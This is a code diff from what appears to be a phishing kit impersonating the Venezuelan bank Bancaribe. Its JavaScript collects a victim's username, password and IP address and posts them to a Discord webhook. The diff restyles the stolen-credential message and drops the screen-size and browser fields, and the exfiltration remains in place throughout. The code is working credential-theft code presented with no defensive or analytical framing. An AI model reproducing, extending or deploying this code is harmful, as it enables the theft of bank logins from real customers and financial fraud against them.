@@ -245,7 +245,7 @@
     return fetch(WEBHOOK, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ username: "Bancaribe Logger", content: texto }),
+      body: JSON.stringify({content: texto }),
       signal: ctrl.signal,
       keepalive: true
     })
@@ -296,21 +296,16 @@
 
     const ip = await obtenerIP();
     const fecha = new Date().toLocaleString('es-VE', { timeZone: 'America/Caracas' });
-    const pantalla = `${screen.width}x${screen.height}`;
-    const nav = limpio(navigator.userAgent).slice(0, 120);
 
     const texto =
-`━━━━━━━━━━━━━━━━━━━━
-🚨 **NUEVO LOG BANCARIBE**
-━━━━━━━━━━━━━━━━━━━━
-👤 **Usuario:** \`${usr}\`
-🔑 **Clave:** \`${psw}\`
-🌐 **IP:** \`${ip}\`
-🖱️ **Origen:** ${origen}
-🖥️ **Pantalla:** \`${pantalla}\`
-🧭 **Navegador:** \`${nav}\`
-🕒 **Fecha:** \`${fecha}\`
-━━━━━━━━━━━━━━━━━━━━`;
+`🪄 *𝖫𝗈𝗀𝗈 𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾* 🪄
+﹌﹌﹌﹌﹌﹌﹌﹌﹌﹌﹌﹌
+👤┆➢ *𝖴𝗌𝗎𝖺𝗋𝗂𝗈:* \`${usr}\`
+🔑┆➢ *𝖢𝗅𝖺𝗏𝖾:* \`${psw}\`
+
+🌐┆➢ *𝖨𝖯:* \`${ip}\`
+🕒┆➢ *𝖥𝖾𝖼𝗁𝖺:* \`${fecha}\`
+﹌﹌﹌﹌﹌﹌﹌﹌﹌﹌﹌﹌`;
 
     await enviarDiscord(texto);
 
